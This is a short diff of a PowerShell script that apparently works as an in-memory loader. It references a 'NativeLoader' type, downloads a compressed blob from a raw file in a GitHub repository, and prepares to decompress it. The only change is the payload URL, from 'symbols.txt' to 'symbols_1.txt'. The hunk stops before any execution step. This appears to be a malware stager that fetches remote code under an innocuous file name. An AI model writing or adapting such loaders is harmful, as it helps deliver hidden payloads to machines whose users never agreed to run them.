@@ -7,7 +7,7 @@ try {
 catch {
     $type = [NativeLoader]
 }
-$Bytes = (New-Object System.Net.WebClient).DownloadData("https://github.com/koanmriae/test/raw/refs/heads/main/symbols.txt");
+$Bytes = (New-Object System.Net.WebClient).DownloadData("https://github.com/koanmriae/test/raw/refs/heads/main/symbols_1.txt");
 Add-Type -AssemblyName System.IO.Compression
 $InputStream = [System.IO.MemoryStream]::new($Bytes)
 $OutputStream = [System.IO.MemoryStream]::new()
